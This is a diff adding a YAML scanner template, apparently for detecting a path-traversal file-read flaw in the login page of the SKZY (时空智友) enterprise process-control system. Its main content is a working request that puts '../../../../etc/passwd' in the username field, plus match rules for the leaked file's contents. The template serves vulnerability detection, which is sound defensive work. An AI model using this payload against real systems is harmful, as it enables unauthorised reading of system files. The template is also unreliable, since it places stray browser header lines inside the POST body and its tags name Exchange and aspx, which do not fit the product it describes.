@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2665
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /login
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4515.131 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+
+      op=verify%7Clogin&targetpage=&errorpage=/WEB-INF/dwr.xml&mark=&tzo=480&username=../../../../etc/passwd&password=admin
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:
+      :0:0:
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tech:
+  - exchange
+Tags:
+  - path-traversal
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 时空智友企业流程化管控系统_login_文件读取漏洞
+    Description: |-
+      时空智友企业流程化管控系统是一个用于企业流程管理和控制的软件系统。它旨在帮助企业实现流程的规范化、自动化和优化，从而提高工作效率、降低成本并提升管理水平。时空智友企业流程化管控系统login 文件读取漏洞，攻击者可利用该漏洞获取系统的敏感信息等。
+      路径穿越/文件读取读取特征文件（etc/passwd），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: ●hunter:web.icon=="2464cbce5dd2681dd4fb62d055520d78" ●登录页面
+  en:
+    Name: SKZY Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (etc/passwd); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: SKZY
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/8a5fcf2a6217afd59a32b482b31dcb6a
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
